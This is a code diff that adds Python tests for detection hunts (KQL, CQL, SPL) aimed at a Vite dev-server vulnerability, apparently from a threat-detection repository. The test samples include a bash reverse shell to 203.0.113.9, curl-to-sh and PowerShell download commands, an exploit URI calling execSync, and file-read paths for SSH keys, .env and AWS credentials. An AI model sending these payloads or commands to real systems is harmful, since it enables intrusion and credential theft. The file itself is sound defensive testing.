@@ -233,6 +233,118 @@ def test_nemesiis_kql_lists():
     assert re.search(keyed_rx, "_vti_a1b2c3.aspx") and not re.search(keyed_rx, "default.aspx")
 
 
+# ---------- Vite CVE-2026-140097: shared Node follow-up samples ----------
+# (proc, cmd, parent, grandparent, expected label substring or None)
+NODE_CASES = [
+    ("cmd.exe", 'cmd.exe /d /s /c "whoami"', "node.exe", "", "Recon"),
+    ("whoami.exe", "whoami", "node.exe", "", "Recon"),
+    ("cmd.exe", 'cmd.exe /d /s /c "curl.exe -s http://203.0.113.9/t"', "node.exe", "", "Download"),
+    ("cmd.exe", 'cmd.exe /d /s /c "start /b cmd /c certutil -hashfile cellbudget.exe SHA256"', "node.exe", "", "Download"),
+    ("powershell.exe", "powershell.exe -c \"(New-Object Net.WebClient).DownloadString('http://x/a')\"", "node.exe", "", "Download"),
+    ("cmd.exe", 'cmd.exe /d /s /c "echo ALIVE"', "node.exe", "", "Watchdog"),
+    ("sh", '/bin/sh -c "curl -s http://203.0.113.9/a.sh | sh"', "node", "", "Download"),
+    ("sh", '/bin/sh -c "bash -i >& /dev/tcp/203.0.113.9/443 0>&1"', "node", "", "Reverse Shell"),
+    ("sh", 'sh -c "/usr/bin/id"', "node", "", "Recon"),
+    ("sh", 'sh -c "/usr/bin/id"', "nodejs", "", "Recon"),
+    # benign developer activity under node: must NOT match
+    ("cmd.exe", 'cmd.exe /d /s /c "git rev-parse --short HEAD"', "node.exe", "", None),
+    ("sh", 'sh -c "vite --host 0.0.0.0 --port 5173"', "node", "", None),
+    ("sh", 'sh -c "next dev --hostname 0.0.0.0"', "node", "", None),
+    ("cmd.exe", "cmd /c npm run build", "node.exe", "", None),
+    ("esbuild.exe", "esbuild.exe --service=0.25.0 --ping", "node.exe", "", None),
+    ("cmd.exe", 'cmd.exe /c "whoami"', "explorer.exe", "", None),
+]
+
+
+def _kql_list(src, name):
+    return [x.lower() for x in re.findall(r'"([^"]+)"', re.search(rf"let {name} = dynamic\(\[(.*?)\]\)", src, re.S).group(1))]
+
+
+def vite_kql(proc, cmd, parent, grandparent=""):
+    """Emulate the Vite KQL hunt: parent/grandparent lists, CmdSignal case labels, and the keep rule."""
+    kql = _read("kql/initial-access/vite-dev-server-node-exec.kql")
+    assert kql, "Vite KQL hunt missing"
+    node, shells, tools = (_kql_list(kql, n) for n in ("NodeProcs", "ShellProcs", "DirectTools"))
+    p, pp, gp = proc.lower(), parent.lower(), grandparent.lower()
+    if not ((pp in node and (p in tools or p in shells)) or (gp in node and pp in shells and p in tools)):
+        return None
+    labels = re.findall(r'ProcessCommandLine matches regex @"([^"]+)", "([^"]+)"', kql)
+    cmd_label = next((label for rx_, label in labels if re.search(rx_, cmd)), "")
+    if p not in tools and not cmd_label:
+        return None
+    return cmd_label or re.search(r'iff\(isempty\(CmdSignal\), "([^"]+)"', kql).group(1)
+
+
+def test_vite_kql_node_followup():
+    for proc, cmd, parent, gp, want in NODE_CASES:
+        got = vite_kql(proc, cmd, parent, gp)
+        assert (got is None) if want is None else (got and want in got), (cmd, got, want)
+    # grandchild: node -> cmd -> whoami.exe is caught even when cmd's own line is unremarkable
+    assert vite_kql("whoami.exe", "whoami /all", "cmd.exe", "node.exe")
+    assert vite_kql("whoami.exe", "whoami /all", "cmd.exe", "explorer.exe") is None
+
+
+def cql_label(rel, parent, image, cmd):
+    """Apply a CQL hunt's parent/image/CommandLine filters and first-match case labels."""
+    cql = _read(rel)
+    assert cql, f"{rel} missing"
+    if not re.search(re.search(r"ParentBaseFileName=/(.*)/i", cql).group(1), parent, re.I):
+        return None
+    if not re.search(re.search(r"^\| ImageFileName=/(.*)/i", cql, re.M).group(1), image, re.I):
+        return None
+    cmd_filter = re.search(r"^\| CommandLine=/(.*)/i", cql, re.M)
+    if cmd_filter and not re.search(cmd_filter.group(1), cmd, re.I):
+        return None
+    for line in cql[cql.index("| case {"):].splitlines()[1:]:
+        m = re.search(r'(ImageFileName|CommandLine)=/(.*)/i \| Signal := "([^"]+)"', line)
+        if m and re.search(m.group(2), image if m.group(1) == "ImageFileName" else cmd, re.I):
+            return m.group(3)
+        if line.strip().startswith("*"):
+            return re.search(r'"([^"]+)"', line).group(1)
+    return None
+
+
+def test_vite_cql_node_followup():
+    for proc, cmd, parent, _gp, want in NODE_CASES:
+        image = ("/usr/bin/" if parent == "node" else r"\Device\HarddiskVolume3\Windows\System32" + "\\") + proc
+        got = cql_label("cql/execution/vite-node-recon-download.cql", parent, image, cmd)
+        assert (got is None) if want is None else (got and want in got), (cmd, got, want)
+
+
+# ---------- Vite CVE-2026-140097: exploit requests in web/proxy logs (SPL) ----------
+def vite_spl(uri, query=""):
+    from urllib.parse import unquote
+    spl = _read("spl/initial-access/vite-dev-server-exploit-requests.spl")
+    assert spl, "Vite SPL hunt missing"
+    full = unquote(f"{uri}?{query}")
+    return {n for n, rx in re.findall(r'eval (sig_\w+)=if\(match\(full, "((?:[^"\\]|\\.)*)"\)', spl) if re.search(py(rx), full)}
+
+
+def test_vite_spl_requests():
+    exploit = "/@id/__vite-browser-external:x%22;import('child_process').then(m=>m.execSync('whoami'))//"
+    assert "sig_exploit" in vite_spl(exploit)
+    assert "sig_exploit" in vite_spl("/%40id/__vite-optional-peer-dep:a%22%29%3Bimport.meta.glob%28%27/etc/*%27%29")
+    for path in ("/@fs/etc/passwd", "/@fs/C:/Users/dev/.ssh/id_rsa", "/@fs/home/dev/app/.env", "/@fs/root/.aws/credentials"):
+        assert "sig_fsread" in vite_spl(path), path
+    for benign in ("/@vite/client", "/@id/react", "/@id/__vite-browser-external:node:fs",
+                   "/@id/__vite-optional-peer-dep:sass:vite", "/@id/__vite-optional-peer-dep:postcss-import:tailwindcss", "/@fs/home/dev/app/src/main.ts",
+                   "/node_modules/.vite/deps/react.js", "/@fs/home/dev/app/src/env.ts"):
+        assert not vite_spl(benign, "v=1a2b3c"), benign
+
+
+def test_no_lookbehind_in_kql_or_cql():
+    # Defender KQL uses RE2 (no lookbehind); keep CQL portable too.
+    for f in list((ROOT / "kql").rglob("*.kql")) + list((ROOT / "cql").rglob("*.cql")):
+        assert "(?<=" not in f.read_text(encoding="utf-8") and "(?<!" not in f.read_text(encoding="utf-8"), f.name
+
+
+def test_cql_regex_literals_escape_slashes():
+    # An unescaped / ends a CQL /regex/ early; the delimiter validator cannot see that.
+    for f in (ROOT / "cql").rglob("*.cql"):
+        for body in re.findall(r"=/(.*)/i\b", f.read_text(encoding="utf-8")):
+            assert not re.search(r"(?<!\\)/", body.split("/i ")[0]), (f.name, body)
+
+
 if __name__ == "__main__":
     failed = 0
     for name, fn in list(globals().items()):
